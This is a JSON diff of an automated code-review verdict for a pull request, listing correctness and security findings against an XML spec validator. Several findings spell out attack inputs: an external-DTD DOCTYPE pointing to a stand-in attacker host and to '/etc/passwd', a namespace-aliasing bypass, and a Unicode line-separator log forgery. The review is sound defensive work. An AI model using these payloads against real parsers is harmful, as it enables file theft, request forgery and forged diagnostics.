@@ -1,22 +1,20 @@
 {
-  "briefHash": "145dac0c989e626888b9c3537b4939aaf803f4a37457132be12fcc1e0df2ff61",
+  "briefHash": "911a3a670a8ad3cd9ea60cd11fc68f3badd33b9ce883dd2d7dc449d731dcbdf2",
   "verdict": {
-    "briefHash": "145dac0c989e626888b9c3537b4939aaf803f4a37457132be12fcc1e0df2ff61",
+    "briefHash": "911a3a670a8ad3cd9ea60cd11fc68f3badd33b9ce883dd2d7dc449d731dcbdf2",
     "repo": "swcstudiospace/ultrathink",
     "pr": 503,
-    "headSha": "c28e4068f6729b599d842cf0f24febfbb0f23c6c",
+    "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
     "round": 1,
     "score": {
-      "score": 4,
+      "score": 0,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 0,
-      "openMinors": 1,
+      "openMajors": 5,
+      "openMinors": 4,
       "openNits": 0,
-      "minorDeduction": 0.5,
-      "caps": [
-        "required stage(s) did not run (incumbent): capped at 4/5 until run or owner-waived"
-      ],
+      "minorDeduction": 2,
+      "caps": [],
       "missingStages": [
         "incumbent"
       ],
@@ -27,16 +25,164 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 503,
-        "headSha": "c28e4068f6729b599d842cf0f24febfbb0f23c6c",
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "src/uplift/grammar.ts parseAttrs aliases every prefixed attribute to its local name in the same attrs map used for namespace declarations: foo:xmlns=\"urn:evil\" (foo bound) creates attrs[\"xmlns\"], so n",
+        "body": "src/uplift/grammar.ts parseAttrs aliases every prefixed attribute to its local name in the same attrs map used for namespace declarations: foo:xmlns=\"urn:evil\" (foo bound) creates attrs[\"xmlns\"], so nsUriOf/bindingOf resolve unprefixed STATES/STATE under that element (and repairSpecOnce merge/renest safety) to urn:evil, while a namespace-aware parser treats foo:xmlns as {urn:foo}xmlns and inherits the real default namespace; a TRANSITION in urn:evil can therefore pass declaredFor and be stamped/digested though downstream it is dangling in a different namespace. The same aliasing lets xmlns:grammar (with no genuine grammar attribute) supply attrs.grammar and suppress genuine grammar stamping in toCanonicalSpecRecord, and xmlns:name supply attrs.name.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-2",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 503,
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "src/uplift/grammar.ts declarationEnd/parseSpec skip a prolog DOCTYPE internal subset as an opaque unit (only subset comments are checked) and the PI branch accepts <?xml?> at offset 0 without validati",
+        "body": "src/uplift/grammar.ts declarationEnd/parseSpec skip a prolog DOCTYPE internal subset as an opaque unit (only subset comments are checked) and the PI branch accepts <?xml?> at offset 0 without validating the XML declaration; an otherwise-valid record preceded by <!DOCTYPE BUILD_PROMPT [garbage]> passes validateSpecGrammar and is preserved/stamped/digested by toCanonicalSpecRecord, although a conforming XML parser rejects the internal subset as not well-formed.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-3",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 503,
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "src/uplift/grammar.ts parseSpec pushes one GrammarFailure per invalid character, bad/bare entity and stray '<' with no cap or dedup below the 1,000,000-char cap; a roughly 1MB record with ~900k stray ",
+        "body": "src/uplift/grammar.ts parseSpec pushes one GrammarFailure per invalid character, bad/bare entity and stray '<' with no cap or dedup below the 1,000,000-char cap; a roughly 1MB record with ~900k stray '<' inside the root yields ~900k failure objects/lines and toCanonicalSpecRecord joins all of them into one thrown Error (~90MB), defeating the bounded size_exceeded rejection design.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-4",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 503,
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "src/uplift/grammar.ts declaredFor caches by namespace URI but rescans the whole top-surface subtree on every cache miss; many shallow TRANSITIONs in one surface each carrying a distinct default xmlns ",
+        "body": "src/uplift/grammar.ts declaredFor caches by namespace URI but rescans the whole top-surface subtree on every cache miss; many shallow TRANSITIONs in one surface each carrying a distinct default xmlns force O(transitions x surface_nodes) work in validateSpecGrammar (quadratic within the 1MB cap) instead of one grouping pass by URI.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-5",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 503,
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
+        "kind": "correctness",
+        "severity": "major",
+        "provenance": "panel:ember",
+        "title": "src/uplift/grammar.ts fsm_dangling_transition detail escapes only backslash, CR and LF in the decoded from/to value; a value containing &#8232; or &#8233; emits a literal U+2028/U+2029 into the sectio",
+        "body": "src/uplift/grammar.ts fsm_dangling_transition detail escapes only backslash, CR and LF in the decoded from/to value; a value containing &#8232; or &#8233; emits a literal U+2028/U+2029 into the section 7.5 one-line failure line, breaking the one-line contract for line-oriented consumers.",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-6",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 503,
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "src/uplift/grammar.ts"
         },
-        "title": "Parser-differential FSM bypass via attribute local-name alias pollution: parseAttrs adds attrs[local] for every prefixed attribute, so a bound-prefix attribute foo:xmlns=\"urn:evil\" (an ordinary namesp",
-        "body": "Parser-differential FSM bypass via attribute local-name alias pollution: parseAttrs adds attrs[local] for every prefixed attribute, so a bound-prefix attribute foo:xmlns=\"urn:evil\" (an ordinary namespaced attribute downstream, not a default-namespace declaration) is read back by nsUriOf/bindingOf as xmlns=\"urn:evil\". Unprefixed STATEs under that element therefore get namespaceURI urn:evil in the validator while a namespace-aware downstream parser gives them the inherited default namespace, so a TRANSITION genuinely in urn:evil under a real xmlns takes the states as declared (and repairSpecOnce's merge/renest safety check, which uses the same bindingOf, can splice across parents believing bindings are preserved). The record is then stamped and digested by toCanonicalSpecRecord while downstream FSM resolution differs.\n\nChain: 1) Attacker who influences spec text supplies a record with the required core sections plus one surface: <SURF xmlns=\"urn:root\"> containing <WRAP_A xmlns:foo=\"urn:foo\" foo:xmlns=\"urn:evil\"><STATES><STATE name=\"A\"/></STATES></WRAP_A> and <WRAP_B xmlns=\"urn:evil\"><TRANSITION from=\"A\" to=\"A\"><GUARD>always</GUARD></TRANSITION></WRAP_B>. 2) parseAttrs creates attrs[\"xmlns\"]=\"urn:evil\" on WRAP_A from the foo:xmlns local-name alias; nsUriOf resolves the unprefixed STATES/STATE under WRAP_A to urn:evil, exactly matching the TRANSITION's real urn:evil namespace, so declaredFor (which the codebase's own F-4 tests define as namespace-aware) finds A declared and the dangling/GUARD checks pass; depth exemptions likewise see matching validator namespaces. 3) repairSpecOnce, if invoked on a duplicate/orphan variant of the same shape, consults bindingOf for namespace-safety and is told by the same alias that the destination preserves urn:evil, so it can splice content across parents that a downstream parser rebinds to urn:root/urn:evil differently; the post-repair reparse is fooled identically. 4) toCanonicalSpecRecord re-validates with the same parser, stamps grammar=\"adaptive-tag-grammar/1\" and emits the sha256 digest. 5) A conforming namespace-aware downstream parser treats foo:xmlns as a {urn:foo}xmlns attribute, not a declaration: the STATEs are in urn:root and the TRANSITION in urn:evil, so per the expanded-name scoping the validator was meant to enforce the transition is dangling/ignored downstream - a digest-stamped canonical record whose downstream FSM semantics differ from the validated semantics (state confusion/denial after certification).",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff itself: parseAttrs local-name aliasing in src/uplift/grammar.ts (foo:xmlns -> attrs['xmlns']) consumed by nsUriOf and by repairSpecOnce's bindingOf/mergeNamespaceSafe/renestNamespaceSafe; no deterministic D-ref and no kb-pack this round, hence minor\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Parser-differential FSM bypass via attribute local-name alias pollution: parseAttrs stores attrs[local] for every prefixed attribute, so foo:xmlns=\"urn:evil\" (a {urn:foo}xmlns attribute to a namespace",
+        "body": "Parser-differential FSM bypass via attribute local-name alias pollution: parseAttrs stores attrs[local] for every prefixed attribute, so foo:xmlns=\"urn:evil\" (a {urn:foo}xmlns attribute to a namespace-aware parser, not a default-namespace declaration) creates attrs[\"xmlns\"]=\"urn:evil\". nsUriOf(\"xmlns\") then resolves unprefixed STATES/STATE under that element to urn:evil, declaredFor matches them against a TRANSITION genuinely in urn:evil, and toCanonicalSpecRecord stamps/digests the record. repairSpecOnce's bindingOf also reads the same polluted attrs[\"xmlns\"], so its merge/renest namespace-safety checks share the false binding and the post-repair reparse is fooled identically.\n\nChain: 1) Attacker influencing spec text supplies core sections plus <SURF xmlns=\"urn:root\"><WRAP_A xmlns:foo=\"urn:foo\" foo:xmlns=\"urn:evil\"><STATES><STATE name=\"A\"/></STATES></WRAP_A><WRAP_B xmlns=\"urn:evil\"><TRANSITION from=\"A\" to=\"A\"><GUARD>always</GUARD></TRANSITION></WRAP_B></SURF>. 2) parseAttrs aliases foo:xmlns to attrs[\"xmlns\"]; nsUriOf gives the unprefixed STATE urn:evil in the validator, matching the TRANSITION's real urn:evil URI, so dangling/GUARD checks pass. 3) A namespace-aware downstream parser reads foo:xmlns as an ordinary attribute: STATE is in urn:root, TRANSITION in urn:evil, so the transition is dangling/ignored downstream. 4) toCanonicalSpecRecord has already stamped grammar=\"adaptive-tag-grammar/1\" and emitted the sha256 digest over validator semantics that differ from downstream FSM semantics (state confusion/denial after certification; repairSpecOnce splices can likewise be approved against the false urn:evil binding).",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff itself: bindingOf in repairSpecOnce/mergeNamespaceSafe/renestNamespaceSafe consumes the same attrs[\"xmlns\"] alias created by parseAttrs; no deterministic D-ref and no kb-pack this round, hence minor\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-7",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 503,
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "src/uplift/grammar.ts"
+        },
+        "title": "Chained DTD-blind certification: parseSpec accepts a single prolog DOCTYPE as an opaque unit (declarationEnd skip; the entity pre-scan likewise jumps over declarations), never rejecting SYSTEM/PUBLIC ",
+        "body": "Chained DTD-blind certification: parseSpec accepts a single prolog DOCTYPE as an opaque unit (declarationEnd skip; the entity pre-scan likewise jumps over declarations), never rejecting SYSTEM/PUBLIC external identifiers, parameter-entity references, or internal-subset ATTLIST/ENTITY/ELEMENT declarations, and toCanonicalSpecRecord preserves the prolog verbatim while stamping and digesting the record. Custom general entities used in the body are flagged, but the DTD itself is never evaluated or refused, so a stamped canonical record can carry an external DTD / subset that a conforming downstream parser will process.\n\nChain: 1) Attacker supplies an otherwise valid spec preceded by <!DOCTYPE BUILD_PROMPT SYSTEM \"https://attacker.example/x.dtd\"> or a DOCTYPE internal subset containing <!ENTITY % pe SYSTEM \"file:///etc/passwd\"> %pe; plus ATTLIST defaults. 2) declarationEnd skips the declaration as one opaque span (quote/bracket-aware), the pre-scans skip it as a unit, and no code path rejects external identifiers or evaluates subset declarations, so parse/gate checks pass on the body. 3) toCanonicalSpecRecord slices the prolog through unchanged (rootAt skipping declarations, prefix preserved verbatim), stamps grammar=\"adaptive-tag-grammar/1\" and emits specDigest. 4) Any downstream conforming XML consumer that later opens state/<id>.spec.xml and processes the external subset/DTD (defaults, parameter entities) fetches the attacker URL or local file and derives attributes/text the validator never saw, i.e. SSRF/file-access and semantics divergence on a digest-stamped record.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff itself: toCanonicalSpecRecord preserves the declaration prolog verbatim and only checks root/stamp/gate on parseSpec's opaque-skip view; no deterministic D-ref and no kb-pack this round, hence minor\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-8",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 503,
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "src/uplift/grammar.ts"
+        },
+        "title": "Chained reparse amplification of unbounded failure emission: the prefatory invalid-character and entity scans in parseSpec push one GrammarFailure object (with a full formatted line string) per offend",
+        "body": "Chained reparse amplification of unbounded failure emission: the prefatory invalid-character and entity scans in parseSpec push one GrammarFailure object (with a full formatted line string) per offending character/entity with no cap or dedup, validateSpecGrammar concatenates these with later checks, repairSpecOnce reparses the same input across its phases, and toCanonicalSpecRecord materialises every failure line into one thrown Error string. The 1,000,000-char input cap bounds input bytes but not output cardinality, defeating the stated safety-cap intent.\n\nChain: 1) Attacker-controlled spec just under MAX_PARSE_INPUT_LENGTH containing a valid root/core plus ~10^5-10^6 occurrences of an invalid XML char (e.g. U+0008) and/or non-predefined entity refs (&x;). 2) parseSpec's two whole-input pre-scans emit O(occurrences) failure objects/lines each pass; none is capped (contrast the single size_exceeded failure for oversize input). 3) repairSpecOnce runs up to three phase loops re-parsing the input and validateSpecGrammar re-parses again; toCanonicalSpecRecord then does verify.failures.map(f=>f.line).join(\"; \") (and again for gated failures), building a multi-megabyte-to-tens-of-megabyte string. 4) The driver logging or returning that error (and feeding it back for model repair) spends unbounded CPU/memory/log volume from a single capped-size input: validator-as-DoS despite the size cap.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff itself: toCanonicalSpecRecord joins all failure lines into the thrown Error and repairSpecOnce reparses the same uncapped failure set across phases; no deterministic D-ref and no kb-pack this round, hence minor\" is not driver-verifiable and does not lift the ceiling",
+        "disposition": {
+          "status": "open",
+          "round": 1
+        },
+        "roundRaised": 1,
+        "rubricVersion": "v2"
+      },
+      {
+        "id": "F-9",
+        "repo": "swcstudiospace/ultrathink",
+        "pr": 503,
+        "headSha": "ff863c4226740973edb416bdb415345b0b71906f",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "src/uplift/grammar.ts"
+        },
+        "title": "Log/line injection through fsm_dangling_transition detail: the failure interpolates the raw decoded from/to value escaping only backslash, CR and LF. Valid XML char refs such as &#8232; (U+2028), &#82",
+        "body": "Log/line injection through fsm_dangling_transition detail: the failure interpolates the raw decoded from/to value escaping only backslash, CR and LF. Valid XML char refs such as &#8232; (U+2028), &#8233; (U+2029) and &#133; (U+0085) survive decodeEntities/normalizeAttrValue unchanged (literal U+2028/U+0085 in an attribute value also survive), so the supposedly one-line section-7.5 failure line can embed Unicode line boundaries that many log shippers, terminal renderers and line-splitters (splitting on \\u2028/\\u2029/NEL) treat as new lines.\n\nChain: 1) Attacker sets TRANSITION to=\"A&#8232;GRAMMAR/parse/malformed: <BUILD_PROMPT> at / \\u2014 forged\" (or literal U+2028/U+0085 in the attribute). 2) normalizeAttrValue/decodeEntities yields a target containing the literal separator; the dangling check escapes only \\\\ \\r \\n, so failure() emits it raw inside the normative one-line GRAMMAR/... line. 3) toCanonicalSpecRecord throws failures joined by \"; \" and repair results are returned/logged to the driver/operator/model loop. 4) Any consumer splitting diagnostics on Unicode line boundaries sees a forged second GRAMMAR/ line (fake failure or, crafted inversely, fake acceptance text), corrupting the diagnostic channel an automated repair step or operator relies on to decide/specify rejection reasons.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff itself: decodeEntities preserves valid &#8232;/&#8233;/&#133; references while the dangling-transition escaping covers only backslash/CR/LF; no deterministic D-ref and no kb-pack this round, hence minor\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -53,8 +199,8 @@
       },
       {
         "stage": "ember",
-        "status": "failed",
-        "detail": "ember review transport failed: muse completion failed (muse: workspace root: /home/runner/work/ultrathink/ultrathink (cwd default)\nmuse: plugins: foreign:claude: foreign claude plugin artifact observed as diagnostics only; observe-only by default (/home/runner/work/ultrathink/ultrathink/.claude-plugin/plugin.json)\nmuse: Agent delegation: auto unavailabl)"
+        "status": "ran",
+        "detail": "score 3 confidence 0.8"
       },
       {
         "stage": "claude",
@@ -64,7 +210,7 @@
       {
         "stage": "security",
         "status": "ran",
-        "detail": "1 trio findings"
+        "detail": "4 trio findings"
       },
       {
         "stage": "sca",
@@ -79,7 +225,7 @@
       {
         "stage": "ai-security",
         "status": "ran",
-        "detail": "1 AI finding(s) after ceiling enforcement"
+        "detail": "4 AI finding(s) after ceiling enforcement"
       },
       {
         "stage": "adversary",
@@ -183,30 +329,28 @@
         }
       ]
     },
-    "synthesisAt": 1797263241058,
-    "signature": "becd6434ac65eac92f6e8f0a2d332e20549a03996b00053d22fb66090c3b30de"
+    "synthesisAt": 1797264440032,
+    "signature": "9ec419c768549f17cf345b064cf69e0d74046dd617328d2239dae5ad6768ef1f"
   },
   "panelScore": {
-    "score": 4,
+    "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 0,
-    "openMinors": 1,
+    "openMajors": 5,
+    "openMinors": 4,
     "openNits": 0,
-    "minorDeduction": 0.5,
-    "caps": [
-      "required stage(s) did not run (incumbent): capped at 4/5 until run or owner-waived"
-    ],
+    "minorDeduction": 2,
+    "caps": [],
     "missingStages": [
       "incumbent"
     ],
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 1,
+    "score": 0,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 2,
+    "openMajors": 4,
     "openMinors": 4,
     "openNits": 0,
     "minorDeduction": 2,
@@ -232,21 +376,31 @@
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "2 AI finding(s) after ceiling enforcement"
+      "detail": "3 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "src/uplift/grammar.ts|security|Parser-differential FSM bypass via attribute local-name alias pollution: parseAttrs adds attrs[local] for every prefixed"
+      "src/uplift/grammar.ts|security|Chained DTD-blind certification: parseSpec accepts a single prolog DOCTYPE as an opaque unit (declarationEnd skip; the e",
+      "src/uplift/grammar.ts|security|Chained reparse amplification of unbounded failure emission: the prefatory invalid-character and entity scans in parseSp",
+      "src/uplift/grammar.ts|security|Log/line injection through fsm_dangling_transition detail: the failure interpolates the raw decoded from/to value escapi",
+      "src/uplift/grammar.ts|security|Parser-differential FSM bypass via attribute local-name alias pollution: parseAttrs stores attrs[local] for every prefix",
+      "|correctness|src/uplift/grammar.ts declarationEnd/parseSpec skip a prolog DOCTYPE internal subset as an opaque unit (only subset comm",
+      "|correctness|src/uplift/grammar.ts declaredFor caches by namespace URI but rescans the whole top-surface subtree on every cache miss;",
+      "|correctness|src/uplift/grammar.ts fsm_dangling_transition detail escapes only backslash, CR and LF in the decoded from/to value; a v",
+      "|correctness|src/uplift/grammar.ts parseAttrs aliases every prefixed attribute to its local name in the same attrs map used for names",
+      "|correctness|src/uplift/grammar.ts parseSpec pushes one GrammarFailure per invalid character, bad/bare entity and stray '<' with no c"
     ],
     "incumbentOnly": [
-      "src/uplift/grammar.ts|correctness|Comments inside a DOCTYPE internal subset are never checked for '--' or a trailing '-': declarationEnd jumps from '<!--'",
-      "src/uplift/grammar.ts|correctness|The processing-instruction branch in parseSpec only rejects the reserved target 'xml' away from offset 0; it never valid",
-      "src/uplift/grammar.ts|correctness|parseSpec accepts non-XML whitespace where XML allows only space, tab, CR and LF: TAG_AT_RE and the attribute regexes us",
-      "src/uplift/grammar.ts|security|Chained DTD-blind certification: parseSpec accepts a single prolog DOCTYPE as an opaque unit (declarationEnd skip) and t",
-      "src/uplift/grammar.ts|security|Chained reparse amplification of unbounded failure emission: the pre-scans in parseSpec push one GrammarFailure object a",
-      "src/uplift/grammar.ts|security|The fsm_dangling_transition failure interpolates the raw decoded from/to attribute value into the section 7.5 one-line d"
+      "src/uplift/grammar.ts|correctness|The processing-instruction branch exempts the exact target 'xml' at offset 0 without validating it as an XML declaration",
+      "src/uplift/grammar.ts|security|Chained reparse amplification DoS: per-occurrence unbounded failure emission in parseSpec pre-scans multiplies across re",
+      "src/uplift/grammar.ts|security|Failure emission is unbounded per occurrence: the invalid-character and entity pre-scans, the ]]> scan, stray-'<' handli",
+      "src/uplift/grammar.ts|security|Forged grammar edition stamp via xmlns:grammar local-name alias: the stamp-suppression regex and the stamp verification ",
+      "src/uplift/grammar.ts|security|Major parser differential in parseAttrs: it adds attrs[local] for every prefixed attribute, including namespace declarat",
+      "src/uplift/grammar.ts|security|Parser-differential FSM certification via attribute local-name alias pollution in parseAttrs: prefixed attributes such a",
+      "src/uplift/grammar.ts|security|fsm_dangling_transition escapes only backslash/CR/LF in the decoded from/to value before interpolating it into the secti",
+      "src/uplift/grammar.ts|security|parseSpec skips a prolog DOCTYPE as an opaque declarationEnd unit (only subset comments are checked) and never parses or"
     ]
   },
   "perLens": [
@@ -259,9 +413,9 @@
     },
     {
       "lens": "ember",
-      "raised": 0,
+      "raised": 5,
       "matched": 0,
-      "precision": 1,
+      "precision": 0,
       "recall": 0
     },
     {
@@ -273,7 +427,7 @@
     },
     {
       "lens": "security",
-      "raised": 1,
+      "raised": 4,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -287,7 +441,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-503-c28e4068f672",
+    "runId": "ci-swcstudiospace/ultrathink-503-ff863c422674",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
